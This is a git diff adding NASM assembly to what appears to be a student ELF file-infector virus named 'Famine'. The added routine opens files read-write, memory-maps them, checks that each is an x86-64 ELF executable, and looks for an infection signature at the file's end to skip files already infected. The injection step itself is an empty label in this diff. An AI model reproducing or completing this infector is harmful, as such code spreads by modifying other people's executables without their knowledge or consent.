@@ -19,6 +19,120 @@ cwdpath     resb 0x1000
 
 section .text
 
+process_file:
+    push rbx
+    push r12
+    push r13
+    push r14
+    push r15
+    sub  rsp, 0x100              ; struct stat
+
+    mov  rax, SYS_open
+    lea  rdi, [rel filepath]
+    mov  rsi, O_RDWR
+    mov  rdx, 0
+    syscall
+
+    test rax, rax
+    js   .eof                    ; open failed
+    mov  r12, rax                ; copy fd
+
+    mov  rax, SYS_fstat
+    mov  rdi, r12
+    mov  rsi, rsp
+    syscall
+
+    test rax, rax
+    js   .close_fd
+
+    mov  r13, [rsp + 48]         ; st_size (offset 48)
+    cmp  r13, 64                 ; must at least fit one ELF64 header
+    jl   .close_fd
+
+    mov  rax, SYS_mmap
+    xor  rdi, rdi                ; addr = NULL
+    mov  rsi, r13                ; file size
+    mov  rdx, PROT_RW            ; PROT_READ|PROT_WRITE
+    mov  r10, MAP_SHARED
+    mov  r8,  r12                ; fd
+    xor  r9,  r9                 ; offset = 0
+    syscall
+    cmp  rax, -4096              ; mmap returns -errno as huge unsigned
+    ja   .close_fd
+    mov  rbx, rax                ; rbx = mmap base
+
+    mov  eax, 0x464c457f         ; "\x7FELF" magic bytes
+    cmp  dword [rbx], eax
+    jne  .munmap_close
+
+    cmp  byte [rbx + 4], 2       ; check if 64bit
+    jne  .munmap_close
+
+    cmp  byte [rbx + 5], 1       ; check if little indian
+    jne  .munmap_close
+
+    cmp  byte [rbx + 6], 1       ; EI_VERSION = EV_CURRENT
+    jne  .munmap_close
+
+    movzx eax, word [rbx + 18]
+    cmp  eax, 62				 	; check if x86 arch
+    jne  .munmap_close
+
+    movzx eax, word [rbx + 16]
+    cmp  eax, 2						; ET_EXEC
+    je   .check_phdrs
+    cmp  eax, 3						; ET_DYN
+    jne  .munmap_close
+
+	.check_phdrs:
+		cmp  qword [rbx + 32], 0     ; e_phoff
+		je   .munmap_close
+		cmp  word  [rbx + 56], 0     ; e_phnum
+		je   .munmap_close
+		jmp  .check_infected
+
+	.check_infected:
+		cmp  r13, sig_len            ; must be ≥ sig_len
+		jl   .inject_file
+
+		lea  rdi, [rbx + r13]        ; end of file
+		sub  rdi, sig_len            ; end of file - sig_len
+		lea  rsi, [rel signature]    ; signature string
+		mov  rcx, sig_len            ; sig_len
+		.cmp_sig_loop:
+			mov  al, [rdi]
+			cmp  al, [rsi]
+			jne  .inject_file
+			inc  rdi
+			inc  rsi
+			dec  rcx
+			jnz  .cmp_sig_loop
+			jmp  .munmap_close        ; already infected skip
+
+	.inject_file:
+
+
+	.munmap_close:
+		mov  rax, SYS_munmap
+		mov  rdi, rbx
+		mov  rsi, r13                ;file size
+		syscall
+
+	.close_fd:
+		mov  rax, SYS_close
+		mov  rdi, r12
+		syscall
+
+	.eof:
+		add  rsp, 0x100
+		pop  r15
+		pop  r14
+		pop  r13
+		pop  r12
+		pop  rbx
+		ret
+
+
 process_root:
 	;; r12: cwd fd
 	mov rax, SYS_write
@@ -180,6 +294,8 @@ filepathsize:   dq 0
 cdir:           db ".", 0x0
 pdir:           db "..", 0x0
 nl:             db 0xa
+signature:	    db "Famine version 1.0 (c)oded by Yuuta & beddinoa", 0
+sig_len:    	equ $ - signature - 1
 
 section .text
 
